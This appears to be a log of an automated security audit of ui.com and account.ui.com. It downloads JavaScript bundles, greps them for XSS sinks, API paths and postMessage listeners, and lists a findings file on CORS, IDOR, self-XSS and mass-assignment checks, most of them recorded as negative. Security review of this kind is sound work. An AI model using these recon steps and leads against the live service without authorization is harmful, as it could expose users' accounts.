+/_next/static/chunks/turbopack-077hmtqrhcoji.js
+=== api literals in home html ===
+=== inline src/href weird ===
+http://www.w3.org
+https://blog.ui.com
+https://careers.ui.com
+https://casestudies.ui.com
+https://cdn.cookielaw.org
+https://design.ui.com
+https://dev.visualwebsiteoptimizer.com
+https://facebook.com
+https://geolocation.onetrust.com
+https://help.ui.com
+https://images.svc.ui.com
+https://ir.ui.com
+https://ispdesign.ui.com
+https://schema.org
+https://static.hotjar.com
+https://store.ui.com
+https://twitter.com
+https://ui.com
+https://ui.us8.list-manage.com
+https://uisp.ui.com
+https://wifiman.com
+https://www.facebook.com
+https://www.googletagmanager.com
+https://www.instagram.com
+https://www.linkedin.com
+https://www.redditstatic.com
+https://www.ui.com
+https://www.youtube.com
+https://x.com
+[0m
+[0m$ [0mcd /tmp
+rm -rf wwwchunks && mkdir wwwchunks
+while read -r p; do
+  fn=$(echo "$p" | sed 's#.*/##')
+  curl -sS -m 30 "https://www.ui.com${p}" -o "wwwchunks/$fn" &
+done < www_chunks.txt
+wait
+ls wwwchunks | wc -l
+du -sh wwwchunks
+echo "=== sizes 0 (failed) ==="
+find wwwchunks -size 0 | head
+echo "=== api literals across chunks ==="
+grep -rhoE '/api/[A-Za-z0-9_./?=&-]*' wwwchunks | sort -u | head -60
+echo "=== sink counts ==="
+for pat in 'dangerouslySetInnerHTML' 'innerHTML' 'outerHTML' 'insertAdjacentHTML' 'document.write' 'eval(' 'srcdoc' 'postMessage' 'location.href'; do printf "%s: " "$pat"; grep -rhoF "$pat" wwwchunks | wc -l; done
+37
+3.0M	wwwchunks
+=== sizes 0 (failed) ===
+=== api literals across chunks ===
+/api/geo-ip
+/api/geoip
+/api/sso/v1/user/self
+=== sink counts ===
+dangerouslySetInnerHTML: 28
+innerHTML: 11
+outerHTML: 0
+insertAdjacentHTML: 0
+document.write: 0
+eval(: 0
+srcdoc: 0
+postMessage: 6
+location.href: 16
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+echo "=== unresolved.md headings ==="; grep -nE '^#{1,3} ' result/unresolved.md | head -80
+echo; echo "=== size ==="; wc -l result/unresolved.md
+=== unresolved.md headings ===
+1:# Unresolved items
+3:## 1. Credentialed CORS on sso.ui.com / cloudaccess.svc.ui.com
+28:## 2. Zendesk comment HTML renderer (VULN-20261111-001)
+35:## 3. Authenticated-only routes with no test data
+43:## 4. Account creation
+47:## 5. Passwordless login API (Session 8)
+54:## 6. Invite deep-link `role` forwarded to confirm-invitation (VULN-20261114-001)
+64:## 7. Device-login token endpoints + credentialed CORS (Session 11)
+77:## 8. Clickjacking allowlist on account.ui.com (Session 11)
+88:## 9. Test-account session/MFA operational blockers (updated Session 19)
+114:## 10. Support-file helper consoleID IDOR (Session 17)
+126:## 11. Legacy www.ui.com profile HTML injection (self-XSS, Session 22)
+134:## 12. Zendesk search + second-account MFA (Session 23 status)
+168:## 13. Unauthenticated avatar lookup by UUID (Session 24, excluded)
+181:## 14. `zendesk_login` return_to / CORS + JSONP probe (Session 25, Not Vulnerable)
+200:## 15. Session 26 re-checks (no new unresolved risk; one mechanism documented safe)
+229:## 16. Session 29 — OIDC discovery, MSP IdP authz, auth type-juggling (all negative)
+253:## 17. CyberSecure subscribe flow — org-scoped billing (Session 30)
+263:## 18. Session 31 — credentialed-CORS chain re-verified still blocked
+277:## 19. Session 32 — new in-scope endpoint and cross-account write checks (all negative)
+297:## 20. Session 33 — new in-scope endpoints tested; one residual unresolved
+309:## 21. Session 34 — www redeploy clean; Zendesk-create mass assignment rate-limited
+324:## 22. Session 35 — Zendesk-create mass assignment RESOLVED (negative); trust-device negative
+344:## 23. Session 36 — Zendesk `comment.html_body`/`collaborators` sub-question RESOLVED (negative)
+360:## 24. Session 43 — maildrop OTP delivery unavailable; build rebuild-only
+371:## 25. Session 48 — item 21 RESOLVED (Zendesk create/update mass assignment negative)
+386:## 26. Session 49 — new www deploy audited (negative; no new unresolved risk)
+408:## 27. Session 51 — passkey passwordless flow enabled but no registered passkey
+
+=== size ===
+417 result/unresolved.md
+[0m
+[0m→ [0mRead result/unresolved.md[90m [limit=140][0m
+[0m→ [0mRead result/unresolved.md[90m [offset=140, limit=280][0m
+[0m
+[0m$ [0mcd /tmp
+echo "=== absolute ui.com/ubnt.com URLs in new bundle ==="
+grep -oE 'https?://[A-Za-z0-9._-]+\.(ui|ubnt|uisp)\.com[A-Za-z0-9_./?=&{}%:-]*' acct_new.js | sort -u > new_abs.txt
+wc -l new_abs.txt
+cat new_abs.txt | sort -u | head -100
+=== absolute ui.com/ubnt.com URLs in new bundle ===
+50 new_abs.txt
+https://account.svc.ui.com
+https://account.ui.com
+https://activate.ui.com
+https://billing.svc.ui.com
+https://cap.svc.ui.com
+https://cloudaccess.svc.ui.com
+https://community.ui.com
+https://community.ui.com/
+https://config.ubnt.com
+https://design.ui.com
+https://ecomm.svc.ui.com
+https://enterprise.svc.ui.com
+https://fabric.svc.ui.com
+https://feedback.svc.ui.com
+https://geo.svc.ui.com
+https://help.ui.com/
+https://help.ui.com/hc/en-us
+https://help.ui.com/hc/en-us/articles/360008976393
+https://help.ui.com/hc/en-us/categories/6583256751383
+https://help.ui.com/hc/en-us/requests
+https://images.svc.ui.com/
+https://ips.svc.ui.com
+https://lte-api.svc.ui.com
+https://megaphone.svc.ui.com
+https://mobility.ui.com
+https://rma.ui.com/
+https://secure-uploads.ui.com
+https://sso.ubnt.com
+https://sso.ui.com
+https://sso.ui.com/captcha.js
+https://static.ui.com
+https://static.ui.com/fingerprint/0/2811_51x51.png
+https://static.ui.com/fingerprint/ui/images/
+https://status.ui.com
+https://status.ui.com/
+https://storage.svc.ui.com
+https://store.ui.com
+https://store.ui.com/
+https://trunking.svc.ui.com
+https://u5g-api.svc.ui.com
+https://ues.svc.ui.com
+https://uisp.ui.com
+https://umr.svc.ui.com
+https://unifi.ui.com
+https://www.ui.com/ccpa-request/
+https://www.ui.com/gdpr-request/
+https://www.ui.com/global-request/
+https://www.ui.com/legal/privacypolicy
+https://www.ui.com/legal/privacypolicy/
+https://www.ui.com/legal/termsofservice/
+[0m
+Verifying the new bundle's client-side sinks and listeners (new build audit). Extracting relevant contexts.
+[0m$ [0mcd /tmp
+python3 - <<'PY'
+import re
+s=open('acct_new.js',errors='replace').read()
+print("=== .innerHTML = assignments (context) ===")
+for m in re.finditer(r'\.innerHTML\s*=', s):
+    a=max(0,m.start()-90); b=min(len(s),m.end()+90)
+    seg=s[a:b].replace('\n',' ')
+    print(f"[{m.start()}] {seg}")
+PY
+=== .innerHTML = assignments (context) ===
+[391584] ve()},n)}clear(e){this.node&&((!e||e===`assertive`)&&this.assertiveLog&&(this.assertiveLog.innerHTML=``),(!e||e===`polite`)&&this.politeLog&&(this.politeLog.innerHTML=``))}};function Ay(e,t){
+[391650] eLog&&(this.assertiveLog.innerHTML=``),(!e||e===`polite`)&&this.politeLog&&(this.politeLog.innerHTML=``))}};function Ay(e,t){if(!e)return!1;let n=window.getComputedStyle(e),r=document.scrolli
+[1768349] e==null?b9e:(typeof e==`function`?S9e:x9e)(e)):this.node().textContent}function w9e(){this.innerHTML=``}function T9e(e){return function(){this.innerHTML=e}}function E9e(e){return function(){v
+[1768401] node().textContent}function w9e(){this.innerHTML=``}function T9e(e){return function(){this.innerHTML=e}}function E9e(e){return function(){var t=e.apply(this,arguments);this.innerHTML=t??``}}f
+[1768483] n(){this.innerHTML=e}}function E9e(e){return function(){var t=e.apply(this,arguments);this.innerHTML=t??``}}function D9e(e){return arguments.length?this.each(e==null?w9e:(typeof e==`function`
+[2320733] ntNS(`http://www.w3.org/1998/Math/MathML`,a);break;case`script`:o=s.createElement(`div`),o.innerHTML=`<script><\/script>`,o=o.removeChild(o.firstChild);break;case`select`:o=typeof r.is==`stri
+[2378156] ror(i(61));if(n=r.__html,n!=null){if(a.children!=null)throw Error(i(60));o?.__html!==n&&(e.innerHTML=n)}}break;case`multiple`:e.multiple=r&&typeof r!=`function`&&typeof r!=`symbol`;break;case
+[2381068] ror(i(61));if(n=r.__html,n!=null){if(a.children!=null)throw Error(i(60));o?.__html!==n&&(e.innerHTML=n)}}break;case`children`:if(typeof r==`string`)pn(e,r);else if(typeof r==`number`||typeof 
+[2428355] fault:e}}t.exports={dataScript:function(e){var t=document.createElement(`script`);return t.innerHTML=e,t},gtm:function(e){var t=n.default.tags(e);return{noScript:function(){var e=document.cre
+[2428487] fault.tags(e);return{noScript:function(){var e=document.createElement(`noscript`);return e.innerHTML=t.iframe,e},script:function(){var e=document.createElement(`script`);return e.innerHTML=t.
+[2428575]  e.innerHTML=t.iframe,e},script:function(){var e=document.createElement(`script`);return e.innerHTML=t.script,e},dataScript:this.dataScript(t.dataLayerVar)}},initialize:function(e){var t=e.gt
+[6227726] =(0,P.useState)(!0),u=(0,P.useCallback)(n=>{if(window.SendSafelyDropzone){n.firstChild&&(n.innerHTML=``);try{let o=new window.SendSafelyDropzone(E9t,n);o.url=D9t,o.disableAutoSubmit=!0,o.logo
+[6229434] ,extra:c()}),a(null)}}),p=(0,P.useCallback)(()=>{t.current=null,s(0),n.current&&(n.current.innerHTML=``,u(n.current))},[u]);return{initializeDropzone:d,isDropzoneLoading:c,uploads:o,ongoingUp
+[6270732] MLDocument();s=function(t,n,r){if(n){let i=e.documentElement.querySelector(n);return i&&(i.innerHTML=o(t,r)),e}return e.documentElement.innerHTML=o(t,r),e}}var u=typeof document==`object`&&do
+[6270777] documentElement.querySelector(n);return i&&(i.innerHTML=o(t,r)),e}return e.documentElement.innerHTML=o(t,r),e}}var u=typeof document==`object`&&document.createElement(`template`),d;u&&u.conte
+[6270894] typeof document==`object`&&document.createElement(`template`),d;u&&u.content&&(d=(e,t)=>(u.innerHTML=o(e,t),u.content.childNodes));var f=()=>document.createDocumentFragment().childNodes;e.def
+[0m
+[0m$ [0mcd /tmp
+for t in dompurify DOMPurify sanitize-html xss html-react-parser htmlparser2 sanitize; do printf "%s: " "$t"; grep -oF "$t" acct_new.js | wc -l; done
+echo "=== context around 6270732 (function o definition) ==="
+python3 - <<'PY'
+s=open('acct_new.js',errors='replace').read()
+seg=s[6270000:6271200]
+print(seg)
+PY
+dompurify: 0
+DOMPurify: 0
+sanitize-html: 0
+xss: 0
+html-react-parser: 1
+htmlparser2: 1
+sanitize: 1
+=== context around 6270732 (function o definition) ===
+ `||i===`	`||i===`
+`||i===`\r`||i===`/`},e.revertEscapedCharacters=u})),oSt=s((e=>{var t=aSt(),n=`html`,r=`head`,i=`body`,a=/<([a-zA-Z]+[0-9]?)/;function o(e,t){return t?t.createHTML(e):e}var s=(e,t,n)=>{throw Error("This browser does not support `document.implementation.createHTMLDocument`")},c=(e,t,n)=>{throw Error("This browser does not support `DOMParser.prototype.parseFromString`")},l=typeof window==`object`&&window.DOMParser;if(typeof l==`function`){let e=new l;c=(t,n,r)=>(n&&(t=`<${n}>${t}</${n}>`),e.parseFromString(t,`text/html`)),s=c}if(typeof document==`object`&&document.implementation){let e=document.implementation.createHTMLDocument();s=function(t,n,r){if(n){let i=e.documentElement.querySelector(n);return i&&(i.innerHTML=o(t,r)),e}return e.documentElement.innerHTML=o(t,r),e}}var u=typeof document==`object`&&document.createElement(`template`),d;u&&u.content&&(d=(e,t)=>(u.innerHTML=o(e,t),u.content.childNodes));var f=()=>document.createDocumentFragment().childNodes;e.default=function(e,o){e=t.escapeSpecialCharacters(e);let l=a.exec(e)?.[1]?.toLowerCase();switch(l){case n:{let a=c(e);if(!t.hasOpenTag(e,r)){let e=a.querySelector(r);e?.parentNode?.removeChild(e)}if(!t.hasOpe
+[0m
+[0m$ [0mcd /tmp
+python3 - <<'PY'
+import re
+s=open('acct_new.js',errors='replace').read()
+print("=== message listeners ===")
+for m in re.finditer(r'addEventListener\(\s*[`\'"]message[`\'"]', s):
+    a=max(0,m.start()-200); b=min(len(s),m.end()+320)
+    print(f"\n--- [{m.start()}] ---")
+    print(s[a:b].replace('\n',' '))
+print("\n=== postMessage sends ===")
+for m in re.finditer(r'postMessage\(', s):
+    a=max(0,m.start()-120); b=min(len(s),m.end()+160)
+    print(f"\n--- [{m.start()}] ---"); print(s[a:b].replace('\n',' '))
+PY
+=== message listeners ===
+
+--- [96717] ---
+l.onload=o),c&&(l.onerror=()=>{c(Error(`Failed to load the report dialog script`))}),s){let e=t=>{if(t.data===`__sentry_reportdialog_closed__`)try{s()}finally{ec.removeEventListener(`message`,e)}};ec.addEventListener(`message`,e),l.addEventListener(`error`,()=>{ec.removeEventListener(`message`,e)})}n.appendChild(l)}var Ml=s((e=>{var t=Symbol.for(`react.transitional.element`),n=Symbol.for(`react.portal`),r=Symbol.for(`react.fragment`),i=Symbol.for(`react.strict_mode`),a=Symbol.for(`react.profiler`),o=Symbol.for(`react.consumer`),s=Symbol.for
+
+--- [2569473] ---
+e,(e,t)=>{let i=n(e);!qF(i)&&(r[t]=i)});return t.delete(e),r}}return e};return n(e)},uze=WF(`AsyncFunction`),dze=e=>e&&(XF(e)||YF(e))&&YF(e.then)&&YF(e.catch),fze=((e,t)=>e?setImmediate:t?((e,t)=>($F.addEventListener(`message`,({source:n,data:r})=>{n===$F&&r===e&&t.length&&t.shift()()},!1),n=>{t.push(n),$F.postMessage(e,`*`)}))(`axios@${Math.random()}`,[]):e=>setTimeout(e))(typeof setImmediate==`function`,YF($F.postMessage)),pze=typeof queueMicrotask<`u`?queueMicrotask.bind($F):typeof process<`u`&&process.nextTick||fze,mze=e=>e!=null&&YF(e[
+
+--- [4754669] ---
+ame,{...n},i.error.issues)},fYe=(e,t)=>{let n=t,r=_B.get(e)??new Set;return _B.set(e,r),r.add(n),mYe(),()=>{r.delete(n),r.size||_B.delete(e),mYe()}},pYe=!1,mYe=()=>{let e=_B.size>0;e!==pYe&&(e?window.addEventListener(`message`,dYe):window.removeEventListener(`message`,dYe),pYe=e)},vB=(e,t)=>{let n=(0,P.useEffectEvent)(t);(0,P.useEffect)(()=>fYe(e,e=>n(e)),[e])},yB=e=>{let{organizations:t,isOrganizationsListLoaded:n,isOrganizationsLoadFailed:r,refetchOrganizations:i}=GR(),[a,o]=(0,P.useState)(null),s=e?t.find(t=>t.orgId===e):void 0,c=!!e&&n&
+
+--- [5459332] ---
+.status)?(c(`success`),n(`PROFILE_ORGANIZATION_IDP_SETUP_SUCCESS`,void 0,a)):(c(`failed`),t(i.message?{message:i.message}:{messageId:`PROFILE_ORGANIZATION_IDP_SETUP_FAILED`,values:a}))};return window.addEventListener(`message`,r),()=>{window.removeEventListener(`message`,r)}},[d,t,e,u,n]),(0,P.useEffect)(()=>()=>l(),[l]),{openConsentPopup:(0,P.useCallback)(e=>{if(r.current&&!r.current.closed){r.current.focus(),r.current.location.href=e;return}let n=qlt(),a=window.open(e,`msp-idp-consent`,Jlt(n));if(!a)t({messageId:`PROFILE_ORGANIZATION_IDP_
+
+=== postMessage sends ===
+
+--- [2221976] ---
+nction(){y(D)};else if(typeof MessageChannel<`u`){var k=new MessageChannel,A=k.port2;k.port1.onmessage=D,O=function(){A.postMessage(null)}}else O=function(){_(D,0)};function j(t,n){C=_(function(){t(e.unstable_now())},n)}e.unstable_IdlePriority=5,e.unstable_ImmediatePriority=1,e.unstable_LowP
+
+--- [2569581] ---
+((e,t)=>($F.addEventListener(`message`,({source:n,data:r})=>{n===$F&&r===e&&t.length&&t.shift()()},!1),n=>{t.push(n),$F.postMessage(e,`*`)}))(`axios@${Math.random()}`,[]):e=>setTimeout(e))(typeof setImmediate==`function`,YF($F.postMessage)),pze=typeof queueMicrotask<`u`?queueMicrotask.bind($
+
+--- [2707377] ---
+version:1,...e}),aR=(e,t)=>(e.eventName,void 0),IUe=e=>{let t=`not posted`;return sR(()=>{let n=jUe();n&&(window.parent.postMessage(e,n),t=window.parent===window?`self`:`parent`)}),t},oR=e=>{let t=FUe(e),n=JL(),r=gUe();if(!n&&!r){aR(t,`not sent: no host (web mode)`);return}let i=[],a=!1;if(n
+
+--- [6438873] ---
+status:g$(`status`),idpId:g$(`idpId`),message:g$(`message`)};if(window.opener&&!window.opener.closed){try{window.opener.postMessage(e,window.location.origin)}catch{}window.close()}else window.location.replace(`/#profile`)},[]),null),VTt=e=>setTimeout(()=>{window.location.href=e},2e3),HTt=()=
+[0m
+[0m$ [0mcd /tmp
+python3 - <<'PY'
+s=open('acct_new.js',errors='replace').read()
+def show(name,start,end):
+    print(f"\n===== {name} [{start}:{end}] =====")
+    print(s[start:end].replace('\n',' '))
+# dYe listener definition (before 4754669)
+show('dYe region', 4753500, 4755000)
+# MSP listener r region - find the function r in effect around 5459332
+show('MSP listener region', 5458300, 5460400)
+# postMessage target computation near 2707377
+show('parent postMessage region', 2706800, 2708200)
+PY
+===== dYe region [4753500:4755000] =====
+nauthenticated:t}=HR();(0,P.useEffect)(()=>{e&&t&&oR(MUe())},[e,t])},sYe=!1,cYe=()=>{let e=YL();(0,P.useEffect)(()=>{e&&!sYe&&(sYe=!0,queueMicrotask(()=>LUe({eventName:`bridge.ready`,data:null})))},[e])},lYe={"sso.invalidate":AF(),"billing.invalidate":AF(),"subscribe.cloud-storage.open":OL,"subscribe.site-support.open":VHe,"subscribe.cyber-secure.open":HHe,"org.select":UHe,"subscription.cloud-storage.open":OL,"subscription.cyber-secure.open":BHe},_B=new Map,uYe=e=>{if(typeof e!=`object`||!e)return null;let{eventName:t,reporter:n}=e;return typeof t!=`string`||n===`unifi-account`?null:t},dYe=e=>{let t=uYe(e.data);if(!JL()||e.source!==window.parent){t&&e.data;return}if(!OUe(e.origin)){t&&(`${e.origin}`,e.data);return}let n=RUe(e);if(n===null){t&&e.data;return}let r=_B.get(n.eventName);if(!r?.size){n.eventName;return}let i=lYe[n.eventName].safeParse(n.data);i.success?(n.eventName,r.forEach(e=>{try{e(i.data)}catch(e){queueMicrotask(()=>{throw e})}})):(n.eventName,{...n},i.error.issues)},fYe=(e,t)=>{let n=t,r=_B.get(e)??new Set;return _B.set(e,r),r.add(n),mYe(),()=>{r.delete(n),r.size||_B.delete(e),mYe()}},pYe=!1,mYe=()=>{let e=_B.size>0;e!==pYe&&(e?window.addEventListener(`message`,dYe):window.removeEventListener(`message`,dYe),pYe=e)},vB=(e,t)=>{let n=(0,P.useEffectEvent)(t);(0,P.useEffect)(()=>fYe(e,e=>n(e)),[e])},yB=e=>{let{organizations:t,isOrganizationsListLoaded:n,isOrganizationsLoadFailed:r,refetchOrganizations:i}=GR(),[a,o]=(0,P.useState)(null),s=e?t.find(t=>t.orgId===e):v
+
+===== MSP listener region [5458300:5460400] =====
+h=${Sq},height=${Cq},left=${e},top=${t},menubar=no,toolbar=no,location=yes,resizable=yes,scrollbars=yes`,Ylt=e=>e===eG.CONFIGURED||e===eG.CONFIGURING||e===eG.SYNCING||e===eG.ACTIVE,Xlt=()=>{let e=Kl(),{errorToast:t,successToast:n}=sW(),r=(0,P.useRef)(null),i=(0,P.useRef)(null),[a,o]=(0,P.useState)(!1),[s,c]=(0,P.useState)(`idle`),l=(0,P.useCallback)(()=>{i.current!==null&&(window.clearInterval(i.current),i.current=null)},[]),u=(0,P.useCallback)(()=>{e.invalidateQueries({queryKey:[W.MSP_IDP]})},[e]),d=(0,P.useCallback)(()=>{r.current&&!r.current.closed&&r.current.close(),r.current=null,l(),o(!1)},[l]);return(0,P.useEffect)(()=>{let r=r=>{if(r.origin!==window.location.origin)return;let i=r.data;if(i?.type!==`msp-idp-setup-result`)return;d(),u();let a={idp:dq[e.getQueryData([W.MSP_IDP])?.provider??$W.MICROSOFT_ENTRA]};Ylt(i.status)?(c(`success`),n(`PROFILE_ORGANIZATION_IDP_SETUP_SUCCESS`,void 0,a)):(c(`failed`),t(i.message?{message:i.message}:{messageId:`PROFILE_ORGANIZATION_IDP_SETUP_FAILED`,values:a}))};return window.addEventListener(`message`,r),()=>{window.removeEventListener(`message`,r)}},[d,t,e,u,n]),(0,P.useEffect)(()=>()=>l(),[l]),{openConsentPopup:(0,P.useCallback)(e=>{if(r.current&&!r.current.closed){r.current.focus(),r.current.location.href=e;return}let n=qlt(),a=window.open(e,`msp-idp-consent`,Jlt(n));if(!a)t({messageId:`PROFILE_ORGANIZATION_IDP_POPUP_BLOCKED`});else{try{a.moveTo(n.left,n.top),a.resizeTo(Sq,Cq)}catch{}a.focus(),r.current=a,o(!0),c(`idle`),l(),i.current=window.setInterval(()=>{(!r.current||r.current.closed)&&(l(),r.current=null,o(!1),c(e=>e===`idle`?`failed`:e),u())},Klt)}},[t,u,l]),isConsentInProgress:a,consentOutcome:s}},wq=MF({metadataFile:cRe(File,{error:`PROFILE_ORGANIZATION_IDP_GOOGLE_METADATA_REQUIRED`}).refine(e=>/xml/i.test(e.type)||/\.xml$/i.test(e.name),{error:`PROFILE_ORGANIZATION_IDP_GOOGLE_METADATA_INVALID`}),googleDomain:wF().trim().min(1,`PROFILE_ORGANIZATION_IDP_GOOGLE_DOMAIN_REQUIRED`).regex(/^[a-z0-9]([a-z0-9-]*[a-z0-9])?(\.[a-z0-9]([a-z0-9-]*[a-z0-9])?)+$/i,`PROFILE_ORGANIZATION_IDP_GOOGLE_DOMAIN_INVALID`),clientId:wF(
+
+===== parent postMessage region [2706800:2708200] =====
+,MUe=()=>({eventName:`sso.account.not_authenticated`,data:null}),eR=e=>e.length?{keys:e}:{},tR=(...e)=>({eventName:`billing.mutated`,data:eR(e)}),nR=(...e)=>({eventName:`sso.mutated`,data:eR(e)}),rR=(...e)=>({eventName:`msp.mutated`,data:eR(e)}),NUe=()=>({eventName:`subscribe.cancelled`,data:null}),iR=e=>({eventName:`subscribe.completed`,data:e}),PUe=(e,t,n)=>{let r=typeof e==`function`?e(t,n):e;return r?Array.isArray(r)?r:[r]:[]},FUe=e=>({reporter:wHe,version:1,...e}),aR=(e,t)=>(e.eventName,void 0),IUe=e=>{let t=`not posted`;return sR(()=>{let n=jUe();n&&(window.parent.postMessage(e,n),t=window.parent===window?`self`:`parent`)}),t},oR=e=>{let t=FUe(e),n=JL(),r=gUe();if(!n&&!r){aR(t,`not sent: no host (web mode)`);return}let i=[],a=!1;if(n||window.parent===window){let e=IUe(t);e===`parent`&&i.push(`parent frame`),a=e===`self`}if(r){let e=window.webkit?.messageHandlers?.iosApp;e?.postMessage&&sR(()=>e.postMessage?.(t))&&i.push(`iOS app`);let n=window.androidNativeApp;n?.postMessage&&sR(()=>n.postMessage?.(JSON.stringify(t)))&&i.push(`Android app`)}aR(t,i.length?`sent to ${i.join(`, `)}`:a?`not sent: no host found (only posted to this window)`:`not sent: no host found`)},sR=e=>{try{return e(),!0}catch(e){return Wi(e),!1}},LUe=e=>{let t=FUe(e);if(!JL()){aR(t,`not sent: not embedded`);return}let n=IUe(t);aR(t,n===`parent`?`sent to parent frame`:n===`self`?`not sent: no parent frame
+[0m
+[0m$ [0mcd /tmp
+python3 - <<'PY'
+import re
+s=open('acct_new.js',errors='replace').read()
+for name in ['OUe','jUe','JL','gUe','RUe','AF','OL','VHe','HHe','UHe','BHe']:
+    # find definition: name= (arrow or function) preceded by , ; or start
+    for m in re.finditer(r'(?<![\w$.])'+re.escape(name)+r'\s*=', s):
+        a=m.start(); b=min(len(s),a+420)
+        seg=s[a:b]
+        # only print plausible definitions (short)
+        if '=>' in seg[:60] or 'function' in seg[:30] or 'use' in seg[:20] or 'Zod' in seg[:120]:
+            print(f"\n===== {name} @ {a} =====")
+            print(seg.replace('\n',' '))
+            break
+PY
+===== OUe @ 2695004 =====
+OUe=e=>e.startsWith(`https://`)&&FL(e),kUe=()=>{let e=window.location.ancestorOrigins?.[0];if(e)return e;if(!document.referrer)return null;try{return new URL(document.referrer).origin}catch{return null}},AUe=e=>{if(!JL())return!1;let t=ZL();if(!t)return!1;try{let{origin:n}=new URL({api:{accountBE:{base:`https://account.svc.ui.com`,paths:{zendeskUser:`zendesk/user`,zendeskCreateTicket:`zendesk/ticket`,zendeskOpenTicke
+
+===== jUe @ 2706561 =====
+jUe=()=>{if(XL.Prod!==`prd`)return`*`;let e=kUe();return e&&OUe(e)?e:null},$L=e=>({eventName:`sso.account.changed`,data:{first_name:e.first_name??null,last_name:e.last_name??null,username:e.username,email:e.email,picture:e.picture??null}}),MUe=()=>({eventName:`sso.account.not_authenticated`,data:null}),eR=e=>e.length?{keys:e}:{},tR=(...e)=>({eventName:`billing.mutated`,data:eR(e)}),nR=(...e)=>({eventName:`sso.mutated
+
+===== JL @ 2694738 =====
+JL=()=>CUe()!==null,YL=()=>qL()!==null,XL={Prod:`prd`,Df:`df`,Stg:`stg`,Dev:`dev`,Local:`local`};XL.Prod,XL.Df,XL.Stg,XL.Dev,XL.Local;var wUe=e=>t=>e.includes(t)?t:null,TUe=wUe(Object.values(CHe)),EUe=HL(SHe,TUe),ZL=EUe.getValue;EUe.setValue;var DUe=()=>UL(SHe,TUe),OUe=e=>e.startsWith(`https://`)&&FL(e),kUe=()=>{let e=window.location.ancestorOrigins?.[0];if(e)return e;if(!document.referrer)return null;try{return new 
+
+===== gUe @ 2694365 =====
+gUe=hUe.getValue;hUe.setValue;var _Ue=()=>pUe(mUe),WL=`embeddedView`,GL=function(e){return e.Default=`true`,e.Minimal=`minimal`,e}({}),KL=`false`,vUe=e=>e===`true`?`true`:e===`minimal`?`minimal`:e===KL?KL:null,yUe=HL(WL,vUe),bUe=e=>e===null||e===KL?null:e,xUe=e=>e&&iUe(),SUe=e=>{let t=bUe(e);return xUe(t!==null)?t:null},CUe=()=>SUe(yUe.getValue()),qL=()=>SUe(UL(WL,vUe)),JL=()=>CUe()!==null,YL=()=>qL()!==null,XL={Prod
+
+===== RUe @ 2708290 =====
+RUe=e=>{let t=KHe.safeParse(e.data);return t.success?t.data:null},cR=new ud({mutationCache:new id({onSuccess:(e,t,n,r)=>{let i=r.options.meta?.bridge;if(i)try{PUe(i,e,t).forEach(oR)}catch(e){Wi(e)}}})}),{api:{billing:lR}}={api:{accountBE:{base:`https://account.svc.ui.com`,paths:{zendeskUser:`zendesk/user`,zendeskCreateTicket:`zendesk/ticket`,zendeskOpenTickets:`zendesk/tickets`,zendeskClosedTickets:`zendesk/tickets/c
+[0m
+[0m$ [0mcd /tmp/wwwchunks
+python3 - <<'PY'
+import re,glob,os
+for f in sorted(glob.glob('*.js')):
+    s=open(f,errors='replace').read()
+    for m in re.finditer(r'dangerouslySetInnerHTML\s*:\s*\{|dangerouslySetInnerHTML\s*=\s*\{\{?', s):
+        a=m.end(); b=min(len(s),a+160)
+        seg=s[a:b].replace('\n',' ')
+        # only show ones with __html
+        if '__html' in seg[:120]:
+            print(f"{f} @ {m.start()}: {seg[:150]}")
+PY
+0_lc_wgogeg20.js @ 4254: __html:a.errorThemeCss}})}),(0,n.jsxs)("body",{children:[(0,n.jsx)("div",{style:a.errorStyles.container,children:(0,n.jsxs)("div",{style:a.errorStyles
+0brg1p2q4r4lj.js @ 6859: __html:` [data-radix-scroll-area-viewport] {   scrollbar-width: none;   -ms-overflow-style: none;   -webkit-overflow-scrolling: touch; } [data-radix-s
+0yd1lqfc4d3zg.js @ 34595: __html:e}},r=this.instance.options.nonce||eX();return r&&(t.nonce=r),[c.default.createElement("style",Object.assign({},t,{key:"sc-0-0"}))]},this.seal=
+1mw5-yla_ssfx.js @ 34083: __html:n}})]})}],239077),e.s([],567550)},197820,585597,347403,e=>{"use strict";var t=e.i(645898),r=e.i(967858),i=e.i(679262),n=e.i(824885);let l=n.q` 
+1mw5-yla_ssfx.js @ 37215: __html:c}})]})}],347403),e.s([],197820)},224367,572390,e=>{"use strict";var t=e.i(645898),r=e.i(51118),i=e.i(958383),n=e.i(351540);e.s(["f",0,({href:e
+2ngkk7f8kkkw8.js @ 21263: __html:t(A.title)}}),A.description&&(0,a.jsx)(AP,{children:t(A.description)})]}),(0,a.jsxs)(AY,{children:[A.slides.map(A=>(0,a.jsxs)(AX,{$isActive:!1,
+2ngkk7f8kkkw8.js @ 21544: __html:t(A.text)}})]},`item-${A.id}`)),(0,a.jsx)(A0,{href:A.cta.link??"#",children:t(A.cta.text)}),A?.slides?.length<4&&(0,a.jsx)(AX,{$isActive:!1})]}
+3gomt5m37pu_v.js @ 14623: __html:this.rootHtml}}):this.props.children}}let u=i;("function"==typeof n.default||"object"==typeof n.default&&null!==n.default)&&void 0===n.default.
+404fr9dl8t71y.js @ 478201: __html:n(e.description)}}),children:(0,d.jsxs)(rJ,{$withHover:!0,$isActive:g===e,ref:e=>{i.current[o]=e},...p(e.url),children:[!!e?.icon?.src&&(0,d.js
+404fr9dl8t71y.js @ 483681: __html:n(e.description)}})]},e.id))}),(0,d.jsx)(ns,{$columnCount:y,children:e?.map(e=>(0,d.jsxs)(nu,{children:[(e?.items??[]).filter(({isOverview:e})=
+404fr9dl8t71y.js @ 484187: __html:n(e.description)}})]}),!!e.items?.length&&e.items?.map(e=>(0,d.jsxs)(nb,{...f(e.url),ref:o=>{m.current[e.id]=o},onMouseEnter:()=>s(e.id),onMous
+404fr9dl8t71y.js @ 516096: __html:t(o.description)}})]}),!!o?.isOverview&&(0,d.jsx)(n0,{href:n,onNavigate:e=>r?.(e,n),children:t("commons.menu.label.compareAll")}),!!o?.isNew&&(
+404fr9dl8t71y.js @ 879875: __html:r}},e??n))]})}),(0,o.jsx)(o.Fragment,{children:e})}])}]);
+[0m
+Both new builds show no new surface (same 105 API literals, 39 routes, same sink/source classes). Recording build evidence, then runtime verification.
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+mkdir -p result/client-side/account.ui.com/traffic result/client-side/www.ui.com/traffic result/server-side/account.ui.com/traffic
+cat > result/client-side/account.ui.com/traffic/session52-build.txt <<'EOF'
